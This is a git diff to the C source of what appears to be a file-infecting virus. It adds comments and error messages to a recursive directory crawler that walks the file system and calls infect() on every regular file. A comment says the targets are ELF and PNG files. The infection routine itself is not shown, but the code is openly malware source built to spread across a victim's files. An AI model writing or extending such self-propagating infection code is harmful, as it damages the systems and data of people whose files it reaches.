@@ -54,39 +54,62 @@ static t_entry_type	getEntryType(const char *filepath)
  */
 t_crawling_status	crawl(char *current_location, size_t iteration)
 {
+	// "de" is the structure who represente the current entry on the directory.
+	// It provided information like his name, his mode (if is file, directory,
+	// symlink, ...) and many more information
 	struct dirent		*de;
+	// "dir_ptr" is simply a pointer to the current directory
 	DIR					*dir_ptr;
+	// "new_location" is a string who will contain the new location path on the
+	// system. He is craft with the location we are currently on and the entry
+	// we currently have
 	char				*new_location = NULL;
+	// "cr" is an enum with error code to keep a trace in case of failure on the crawler part
 	t_crawling_status	cr = CRAWLER_CONTINUE;
 
 	if (iteration == MAX_RECURSION)
 		return (CRAWLER_STOP);
+
+	// Open the current directory
 	dir_ptr = opendir(current_location);
 	if (!dir_ptr)
+	{
+		fprintf(stderr, "Error: Failed to open the directory %s\n", current_location);
 		return (CRAWLER_ERROR);
+	}
 
 	while ((de = readdir(dir_ptr)))
 	{
+		// Ignore directory . and ..
 		if (fn_strcmp(de->d_name, ".") == 0 || fn_strcmp(de->d_name, "..") == 0)
 			continue;
+		// Create the string with the new location on it /!\ memory allocation here
 		new_location = createNextLocation(current_location, de->d_name);
 		if (!new_location)
+		{
+			fprintf(stderr, "Error: Failed to allocated memory for %s/%s\n", current_location, de->d_name);
 			goto epilogue;
+		}
 
 		t_entry_type	type = getEntryType(new_location);
 		if (type == ENTRY_DIR)
 		{
+			// If the current entry is a directory, our program will be recursivelly called
+			// the function himself to go on the directory and sesarch for file on it
 			cr = crawl(new_location, iteration + 1);
 			if (cr == CRAWLER_ERROR)
 				goto epilogue;
 		}
 		else if (type == ENTRY_REGULAR)
 		{
-			printf("Infecting %s\n", de->d_name);
+			// If the entry is a regular file, our program will try to infect it if is
+			// and ELF or PNG file
+			printf("Infecting %s\n", new_location);
 			infect(new_location);
 		}
 		if (new_location)
 		{
+			// Since new_location is allocated, we need to free it
 			free(new_location);
 			new_location = NULL;
 		}
